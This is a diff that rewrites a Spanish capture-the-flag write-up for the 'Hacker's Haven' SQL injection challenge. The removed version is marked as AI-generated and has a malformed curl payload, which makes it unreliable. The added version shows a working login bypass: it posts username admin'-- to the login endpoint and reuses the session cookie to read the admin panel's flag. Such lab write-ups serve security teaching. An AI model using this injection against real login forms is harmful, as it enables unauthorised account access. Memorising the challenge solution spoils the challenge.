@@ -1,54 +1,36 @@
-# Writeup: Hacker's Haven SQL Injection
+# Solución: Hacker's Haven: SQL Injection
 
-> Generado automáticamente por IA — verificar antes de usar
+## Vector de ataque
 
-## Vector de Ataque
+`POST /login` concatena `username` y `password` en la consulta SQL. Cualquier fila devuelta inicia
+sesión con el nombre de usuario de esa fila; el panel de administración (`/admin`) muestra la flag al
+usuario `admin`.
 
-The login form is vulnerable to SQL injection. By injecting malicious SQL code, an attacker can bypass the login system and gain access to the admin's account.
+## Herramientas
 
-## Herramientas Necesarias
-
-- `curl`
+- `curl` (o un navegador)
 
 ## Pasos
 
-### Reconnaissance
-
-Identify the login form and its endpoint.
+### 1. Saltarse el login como admin
 
 ```bash
-curl -X GET http://target:80/login
+curl -s -i -c jar.txt -d "username=admin'--&password=x" http://OBJETIVO/login
+# HTTP/1.0 302 Found
+# Location: /admin
+# Set-Cookie: session=...
 ```
 
-### Exploitation
+`admin'--` cierra la cadena y comenta la comprobación de la contraseña, así que la consulta devuelve la
+fila del administrador.
 
-Inject malicious SQL code into the username field to bypass the login system.
+### 2. Abrir el panel de administración con esa sesión
 
 ```bash
-curl -X POST -d 'username=admin' OR 1=1 --&password=anything' http://target:80/login
+curl -s -b jar.txt http://OBJETIVO/admin
+# <h1>Admin panel</h1><p>Forum secret: CTF{...}</p>
 ```
 
-### Flag_capture
+## La flag
 
-Access the admin's account and retrieve the flag.
-
-```bash
-curl -X GET http://target:80/admin
-```
-
-## Flag
-
-`CTF{SQL_injection_is_so_ez}`
-
-## Writeup Detallado
-
-# Writeup: Hacker's Haven SQL Injection
-## Introduction
-The Hacker's Haven challenge is a web security challenge that involves exploiting a SQL injection vulnerability in a login form.
-## Reconnaissance
-The first step is to identify the login form and its endpoint. This can be done by sending a GET request to the `/login` endpoint.
-## Exploitation
-The next step is to inject malicious SQL code into the username field to bypass the login system. This can be done by sending a POST request to the `/login` endpoint with the malicious SQL code in the username field.
-## Flag Capture
-Finally, access the admin's account and retrieve the flag by sending a GET request to the `/admin` endpoint.
-
+Se genera para cada instancia del reto: `CTF{SQL_injection_is_so_ez_<16 caracteres hexadecimales>}`.
